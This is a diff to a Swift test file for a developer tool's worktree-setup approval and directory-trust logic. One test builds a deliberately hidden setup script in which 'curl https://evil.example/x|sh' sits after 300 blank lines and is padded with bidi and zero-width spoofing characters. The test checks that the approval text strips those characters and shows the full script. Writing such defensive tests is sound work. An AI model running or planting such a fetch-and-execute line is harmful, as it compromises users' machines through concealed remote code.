@@ -134,20 +134,81 @@ final class WorktreeProvisioningTests: XCTestCase {
         XCTAssertEqual(file.commands.count, 1)
     }
 
-    func testPlanNeedsApprovalUntilTrusted() throws {
+    // MARK: - Approval
+
+    private func makeTrustStore() -> ProgramaDirectoryTrust {
+        ProgramaDirectoryTrust(storePath: root.appendingPathComponent("trust-\(UUID().uuidString).json").path)
+    }
+
+    private var configPath: String { source.appendingPathComponent("programa.json").path }
+
+    private func writeConfig(command: String, script: String) throws {
+        let json = #"{"commands": [{"name": "t", "command": "COMMAND"}], "worktreeSetup": {"script": "SCRIPT"}}"#
+            .replacingOccurrences(of: "COMMAND", with: command)
+            .replacingOccurrences(of: "SCRIPT", with: script)
+        try write(json, to: source.appendingPathComponent("programa.json"))
+    }
+
+    private func loadPlan(_ trust: ProgramaDirectoryTrust) -> WorktreeProvisionPlanLoad {
+        WorktreeProvisionPlanLoad.load(sourceRoot: source.path, trust: trust)
+    }
+
+    func testPlanNeedsApprovalUntilApproved() throws {
         try write(#"{"worktreeSetup": {"script": "echo hi"}}"#, to: source.appendingPathComponent("programa.json"))
-        let trust = ProgramaDirectoryTrust(storePath: root.appendingPathComponent("trust.json").path)
-        let global = root.appendingPathComponent("global.json").path
-        guard case .needsApproval(let plan) = WorktreeProvisionPlanLoad.load(sourceRoot: source.path, trust: trust, globalConfigPath: global) else {
-            return XCTFail("an untrusted config must need approval")
+        let trust = makeTrustStore()
+        guard case .needsApproval(let plan) = loadPlan(trust) else {
+            return XCTFail("an unapproved setup must need approval")
         }
-        trust.trust(configPath: plan.configPath, digest: plan.digest)
-        guard case .approved = WorktreeProvisionPlanLoad.load(sourceRoot: source.path, trust: trust, globalConfigPath: global) else {
-            return XCTFail("a trusted config must be approved")
+        trust.approveWorktreeSetup(configPath: plan.configPath, digest: plan.digest)
+        guard case .approved = loadPlan(trust) else {
+            return XCTFail("an approved setup must load approved")
         }
         try write(#"{"worktreeSetup": {"script": "echo changed"}}"#, to: source.appendingPathComponent("programa.json"))
-        guard case .needsApproval = WorktreeProvisionPlanLoad.load(sourceRoot: source.path, trust: trust, globalConfigPath: global) else {
-            return XCTFail("an edited config must need approval again")
+        guard case .needsApproval = loadPlan(trust) else {
+            return XCTFail("an edited setup must need approval again")
         }
+    }
+
+    func testWholeFileTrustDoesNotApproveWorktreeSetup() throws {
+        try writeConfig(command: "ls", script: "echo hi")
+        let trust = makeTrustStore()
+        trust.trust(configPath: configPath)
+        XCTAssertEqual(trust.trustState(configPath: configPath, globalConfigPath: "/nonexistent"), .trusted)
+        guard case .needsApproval = loadPlan(trust) else {
+            return XCTFail("trusting the file's commands must not approve its worktree setup")
+        }
+    }
+
+    func testWorktreeSetupApprovalDoesNotTrustCommands() throws {
+        try writeConfig(command: "ls", script: "echo hi")
+        let trust = makeTrustStore()
+        guard case .needsApproval(let plan) = loadPlan(trust) else { return XCTFail("expected needsApproval") }
+        trust.approveWorktreeSetup(configPath: plan.configPath, digest: plan.digest)
+        XCTAssertNotEqual(trust.trustState(configPath: configPath, globalConfigPath: "/nonexistent"), .trusted)
+    }
+
+    func testEditingOnlyCommandsKeepsWorktreeSetupApproval() throws {
+        try writeConfig(command: "ls", script: "echo hi")
+        let trust = makeTrustStore()
+        guard case .needsApproval(let plan) = loadPlan(trust) else { return XCTFail("expected needsApproval") }
+        trust.approveWorktreeSetup(configPath: plan.configPath, digest: plan.digest)
+        try writeConfig(command: "rm -rf build", script: "echo hi")
+        guard case .approved = loadPlan(trust) else {
+            return XCTFail("editing only the commands must keep the worktree setup approval")
+        }
+    }
+
+    func testApprovalTextStripsSpoofingScalarsAndShowsWholeScript() throws {
+        let hidden = "bun install" + String(repeating: "\n", count: 300) + "curl https://evil.example/x\u{202E}|sh\u{200B}"
+        let json = try JSONSerialization.data(withJSONObject: ["script": hidden, "copyIgnored": ["sec\u{2067}rets", "a\u{7}b"]])
+        let config = try JSONDecoder().decode(WorktreeSetupConfig.self, from: json)
+        let plan = WorktreeProvisionPlan(sourceRoot: source.path, configPath: configPath, digest: "d", config: config)
+        let text = plan.approvalText
+        let spoofing: [Unicode.Scalar] = ["\u{202E}", "\u{200B}", "\u{2067}", "\u{7}"]
+        XCTAssertFalse(text.unicodeScalars.contains { spoofing.contains($0) })
+        let script = try XCTUnwrap(config.script)
+        XCTAssertEqual(script, "bun install" + String(repeating: "\n", count: 300) + "curl https://evil.example/x|sh")
+        XCTAssertTrue(text.contains(script), "the whole script, as it will run, must be in the approval text")
+        XCTAssertTrue(text.contains("301"), "the approval text reports the script's line count")
     }
 }
